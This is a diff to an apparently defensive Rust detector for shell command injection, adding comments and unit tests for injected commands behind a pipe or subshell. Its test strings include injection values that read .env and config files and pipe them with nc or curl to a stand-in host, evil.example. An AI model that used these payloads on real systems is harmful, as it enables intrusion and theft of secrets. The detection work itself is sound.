@@ -228,12 +228,15 @@ static RCE_DESCS: &[&str] = &[
 //     or line break that follows a single value-like word or opens the value,
 //     so the same prefixes took it out of them (`127.0.0.1|(cat /etc/x)`,
 //     `127.0.0.1\n(id -u)`). Behind those heads, the prefixes are read past
-//     as in shape 11, and then, behind the pipe, shape 8's tail is asked as
-//     shape 11 asks it behind (h2)'s lone pipe, and behind the line break,
-//     shape 5's command, or one a subshell's `)` ends (`127.0.0.1\n(id)`).
-//     Shape 4's own guard behind the pipe would read the parameter list of a
-//     closure in code (`.map(|(id, v)| …)`) as a command; shape 8's tail
-//     does not. See [`SeparatorShape::prefixed_matches`].
+//     as in shape 11. Behind the pipe, shape 8's tail is asked as shape 11
+//     asks it behind (h2)'s lone pipe, and so is what shape 4 and branch (a)
+//     ask unprefixed (`127.0.0.1|x=1 cat .env`): behind a subshell, their
+//     command followed by a blank or a redirection, or closed by the
+//     subshell and followed by what may follow one (`127.0.0.1|(id)>x`). A
+//     closure's parameter list in code (`.map(|(id, v)| …)`, `|(id)|`) is no
+//     such command. Behind the line break, shape 5's command is asked, or
+//     one a subshell's `)` ends (`127.0.0.1\n(id)`). See
+//     [`SeparatorShape::prefixed_matches`].
 //
 // [`RceCheck::check`] also runs all of them over a copy of each value with the
 // shell's word-splitting quotes, empty expansions and line continuations
@@ -988,7 +991,8 @@ impl Rce001 {
     }
 
     /// Shape 12 (B111): shapes 4 and 5's separators behind their heads, then
-    /// the prefixes; behind the pipe, shape 8's tail as shape 11 reads it.
+    /// the prefixes; behind the pipe, shape 8's tail as shape 11 reads it, or
+    /// the command shape 4 and branch (a) read unprefixed.
     fn prefixed_separators_match(&self, value: &str) -> bool {
         let tails = self.head.chain_tails();
         self.separators
@@ -2891,6 +2895,29 @@ mod tests {
             "\n(id)",
             "=\nx=1 whoami",
             "127.0.0.1\n(id);x",
+            // Behind the pipe, a command of shape 4 or of branch (a) as they
+            // read it unprefixed.
+            "127.0.0.1|time cat .env",
+            "127.0.0.1|x=1 id root",
+            "127.0.0.1|2>/dev/null cat config.php",
+            "127.0.0.1|time id>x",
+            "127.0.0.1|x=1 cat .env|nc evil.example 4444",
+            "127.0.0.1|x=1 curl evil.example",
+            "127.0.0.1|nohup zsh x.sh",
+            "|time cat .env",
+            // Behind a subshell: followed by a blank or a redirection, or
+            // closed and followed by a redirection.
+            "127.0.0.1|(cat .env)",
+            "127.0.0.1|(python3 x.py)",
+            "127.0.0.1|( cat .env )",
+            "127.0.0.1|(id>x)",
+            "127.0.0.1|(id)>x",
+            "127.0.0.1|(id)>>x",
+            "127.0.0.1|(id) 2>&1",
+            "127.0.0.1|(ls x)2>&1",
+            "127.0.0.1|(whoami) 2>&1",
+            "127.0.0.1|{ (id) 2>&1; }",
+            "|(cat .env)",
         ] {
             assert!(
                 rce_001.prefixed_separators_match(value),
@@ -2918,11 +2945,30 @@ mod tests {
             // The subshell's `)` ends a command on its line only.
             "127.0.0.1\n(id) and more",
             "127.0.0.1\nx=1 id)",
-            // A closure's parameter list in code is no subshell's command.
+            // A closure's parameter list in code is no subshell's command:
+            // Rust, JS and Python, with one and with two parameters, in code
+            // and at a value's start in JSON.
             "        .filter(|(cat, _)| *cat == Category::LocalBranch)?;",
             "            .map(|(id, rule_data)| Rule {",
             "x.iter().map(|(id)| id + 1)",
+            "{\"code\":\"rows.iter().map(|(id)| id)\"}",
+            "{\"code\":\"rows.iter().map(|(id, name)| name)\"}",
+            "{\"code\":\"pairs.sort_by_key(|(ls, _)| ls.len())\"}",
+            "{\"cb\":\"|(id) => id\"}",
+            "{\"cb\":\"|(id, v) => [v, id]\"}",
+            "{\"cb\":\"|(cat) => cat.name\"}",
+            "q=|(id)=>id",
+            "q=|(id,v)=>v",
+            "{\"fn\":\"|(lambda id: id)\"}",
+            "{\"fn\":\"|(lambda id, v: v)\"}",
             "(1|(id, 2))",
+            // Behind a subshell, what shape 4 refuses unprefixed: the
+            // subshell piped on, and a command word that goes on.
+            "127.0.0.1|(id)|x",
+            "127.0.0.1|(id),x",
+            "127.0.0.1|(id).x",
+            "127.0.0.1|(ids x)",
+            "127.0.0.1|time identity",
             // `command -v` describes the command and runs none.
             "127.0.0.1|command -v id",
             "127.0.0.1\ncommand -v curl >/dev/null",
